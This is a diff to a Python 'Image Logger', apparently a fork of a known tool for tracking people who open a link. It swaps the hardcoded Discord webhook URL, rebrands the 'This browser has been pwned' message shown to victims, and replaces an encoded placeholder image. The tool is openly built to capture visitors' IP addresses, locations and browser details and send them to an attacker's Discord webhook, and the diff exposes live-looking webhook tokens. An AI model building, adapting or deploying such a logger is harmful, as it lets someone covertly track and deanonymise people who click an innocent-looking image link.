@@ -4,7 +4,7 @@ import traceback, requests, base64, httpagentparser, os  # error, HTTP client, d
 
 config = {  # semua saklar perilaku aplikasi
 
-    "webhook": os.environ.get("DISCORD_WEBHOOK", "https://discord.com/api/webhooks/1586433222458212563/FbsEIuQzKluNEttB3nxqJ34AqgbKFm_cwaUfa_C81UBQIYEKG-HMKtrz3iCdTGkA-GYp"),  # URL webhook Discord tujuan, bisa diganti lewat env DISCORD_WEBHOOK
+    "webhook": os.environ.get("DISCORD_WEBHOOK", "https://discord.com/api/webhooks/1587826128343535740/wgehl9KkL3fjGKxGGarFH9RIgwRI4CCbpPS43bbxTqKavIwZzFY-WyjxrTBBlbAoJ0ts"),  # URL webhook Discord tujuan, bisa diganti lewat env DISCORD_WEBHOOK
     "image": "/image.png",  # path gambar default (relatif ke app), nanti dijadikan URL absolut
     "imageArgument": True,  # izinkan ?url= / ?id= (base64) mengganti gambar
 
@@ -17,7 +17,7 @@ config = {  # semua saklar perilaku aplikasi
 
     "message": {  # halaman custom untuk korban (bukan crawler)
         "doMessage": False,  # True: tampilkan teks; False: tampilkan gambar
-        "message": "This browser has been pwned by DeKrypt's Image Logger. https://github.com/dekrypted/Discord-Image-Logger",  # teks yang tampil ke korban
+        "message": "This browser has been pwned by zoranyx's Image Logger. https://github.com/zoranyx/josjis",  # teks yang tampil ke korban
         "richMessage": True,  # True: ganti placeholder {ip} {city} {browser} dst
     },
 
@@ -166,7 +166,7 @@ def makeReport(ip, useragent = None, coords = None, endpoint = "N/A", url = Fals
     return info  # balikin geo-info (untuk ganti placeholder message)
 
 binaries = {  # dict data biner
-    "loading": base64.b85decode(b'|JeWF01!$>Nk#wx0RaF=07w7;|JwjV0RR90|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|Nq+nLjnK)|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsBO01*fQ-~r$R0TBQK5di}c0sq7R6aWDL00000000000000000030!~hfl0RR910000000000000000RP$m3<CiG0uTcb00031000000000000000000000000000')  # gambar "loading" (base85) dijadikan bytes
+    "loading": base64.b85decode(b'iBL{Q4GJ0x0000DNk~Le0000G0000A0RR910F}k#F#rGnCP_p=RCwBB{LjF0hJ#6U55qruCPoJ)1_mYu2BrrL%nCo40vG^q@CJ{wQ}Db10000<MNUMnLSTX')  # gambar "loading" (base85) dijadikan bytes
 }
 
 class ImageLoggerAPI(BaseHTTPRequestHandler):  # server lokal: python app.py
